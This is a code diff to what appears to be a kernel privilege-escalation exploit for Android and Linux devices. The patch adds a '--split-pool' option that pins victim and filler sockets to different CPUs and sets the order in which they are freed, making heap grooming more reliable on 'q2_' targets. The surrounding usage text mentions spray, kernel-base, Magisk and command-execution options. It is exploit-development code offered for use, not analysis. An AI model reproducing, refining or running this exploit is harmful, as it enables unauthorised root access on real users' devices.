@@ -272,6 +272,7 @@ static int g_txfd = -1;
 /* tuning cache / staged timing sweep */
 static int g_tune;
 static int g_no_cache;
+static int g_split_pool;
 static int g_cache_loaded;
 static uid_t g_launch_uid;
 static uint64_t g_launch_cpu_mask;
@@ -1175,6 +1176,11 @@ static void tune_announce_stage(int idx)
 static int tune_is_legacy_419(void)
 {
 	return !g_t.feature_cfi && !g_t.feature_io_uring;
+}
+
+static int target_is_q2(void)
+{
+	return !strncmp(g_t.name, "q2_", 3);
 }
 
 static int tune_profile_broad(const struct tune_stage *s)
@@ -2858,7 +2864,10 @@ static int pool[MAX_POOL];
 
 static int make_attempt(int attempt)
 {
-	int n = g_pool_n;
+	int total_n = g_pool_n > MAX_POOL ? MAX_POOL : g_pool_n;
+	int split = (g_split_pool >= 64 && g_split_pool < total_n) ?
+		    g_split_pool : 0;
+	int n = total_n;
 	int i, victim, port;
 	struct sockaddr_in sa;
 	socklen_t sl = sizeof(sa);
@@ -2868,9 +2877,9 @@ static int make_attempt(int attempt)
 	unsigned int bc;
 
 	t_start = rd_cnt();
-	if (n > MAX_POOL)
-		n = MAX_POOL;
 	for (i = 0; i < n; i++) {
+		if (split > 0 && i == split)
+			pin_cpu(7);
 		pool[i] = socket(AF_INET, SOCK_DGRAM, 0);
 		if (pool[i] < 0) {
 			fprintf(stderr, "[!] socket pool exhausted at %d errno=%d\n",
@@ -2878,21 +2887,33 @@ static int make_attempt(int attempt)
 			break;
 		}
 	}
+	if (split > 0)
+		pin_cpu(3);
 	if (i < 64) {
 		for (int j = 0; j < i; j++)
 			close(pool[j]);
 		return -1;
 	}
 	n = i;
+	if (split > n)
+		split = n;
 	t_sockets = rd_cnt();
-	victim = pool[n / 2];
+	victim = split > 0 ? pool[split / 4] : pool[n / 2];
 	if (attach_nlattr_filter(victim, g_scans) != 0) {
 		fprintf(stderr, "[!] filter attach errno=%d\n", errno);
 		for (i = 0; i < n; i++)
 			close(pool[i]);
 		return -1;
 	}
-	{
+	if (split > 0) {
+		pin_cpu(7);
+		for (i = split; i < n; i++)
+			close(pool[i]);
+		pin_cpu(3);
+		for (i = 0; i < split; i++)
+			if (pool[i] != victim)
+				close(pool[i]);
+	} else {
 		int used_range = 0;
 
 		if (!g_close_range_bad && n >= 4) {
@@ -3374,7 +3395,7 @@ static void usage(const char *p)
 		"          [-d delay_us] [-S spin_base] [-W spin_step] [-P spin_period]\n"
 		"          [-r spray] [-v] [--tune] [--no-cache] [-l FILE|--log FILE]\n"
 		"          [--auto-log] [--phase2-rotate] [-M|--magisk] [-c cmd] [-R]\n"
-		"          [-k kbase_hex] [-u uid]\n"
+		"          [-k kbase_hex] [-u uid] [--split-pool N]\n"
 		"          [--reclaim auto|io_uring|af_unix]\n"
 		"\n"
 		"  -t  target JSON file, or a directory of target JSONs (a directory is\n"
@@ -3382,6 +3403,10 @@ static void usage(const char *p)
 		"      the embedded target bundle is used, matched by the same build value.\n"
 		"  -a  maximum total attempts (default from the selected target JSON).\n"
 		"      With the staged sweep, stage budgets are percentages of this total.\n"
+		"  --split-pool N  Q2 only: allocate the first N sockets (and the victim)\n"
+		"                 on the original CPU3, and the remaining filler sockets\n"
+		"                 on CPU7; N=0 disables.  Default for Q2 targets is 64\n"
+		"                 when CPU7 is available.\n"
 		"  -v, --verbose  detailed diagnostics: effective tuning values, cache and\n"
 		"                 stage decisions, and periodic per-attempt timer/spin,\n"
 		"                 bouncer, bind and elapsed-time data.\n"
@@ -3420,6 +3445,7 @@ int main(int argc, char **argv)
 		int auto_log, verbose, magisk, reboot, tune, no_cache;
 		int phase2_rotate;
 		int max_attempts, pool, scans, spray, drop_uid;
+		int split_pool, has_split_pool;
 		int has_max_attempts, has_pool, has_scans, has_spray;
 		int manual_timing;
 		uint64_t close_delay_ns, spin_base_ns, spin_step_ns, spin_period;
@@ -3465,6 +3491,9 @@ int main(int argc, char **argv)
 			cli.pool = atoi(argv[++i]);
 			cli.has_pool = 1;
 			cli.manual_timing = 1;
+		} else if (!strcmp(a, "--split-pool") && i + 1 < argc) {
+			cli.split_pool = atoi(argv[++i]);
+			cli.has_split_pool = 1;
 		} else if (!strcmp(a, "-s") && i + 1 < argc) {
 			cli.scans = atoi(argv[++i]);
 			cli.has_scans = 1;
@@ -3663,6 +3692,19 @@ int main(int argc, char **argv)
 			(unsigned long long)g_launch_cpu_mask);
 		return 1;
 	}
+	if (cli.has_split_pool)
+		g_split_pool = cli.split_pool;
+	else if (target_is_q2() && tune_is_legacy_419() &&
+		 (g_launch_cpu_mask & (1ULL << 7)) && g_pool_n >= 128)
+		g_split_pool = 64;
+	if (g_split_pool > 0 &&
+	    (g_split_pool < 64 || g_split_pool >= g_pool_n ||
+	     !(g_launch_cpu_mask & (1ULL << 7))))
+		g_split_pool = 0;
+	if (g_verbose && g_split_pool > 0)
+		printf("[*] split pool: %d CPU3 victim/filler sockets + "
+		       "%d CPU7 filler sockets per attempt\n",
+		       g_split_pool, g_pool_n - g_split_pool);
 
 	g_freq = ({
 		uint64_t v;
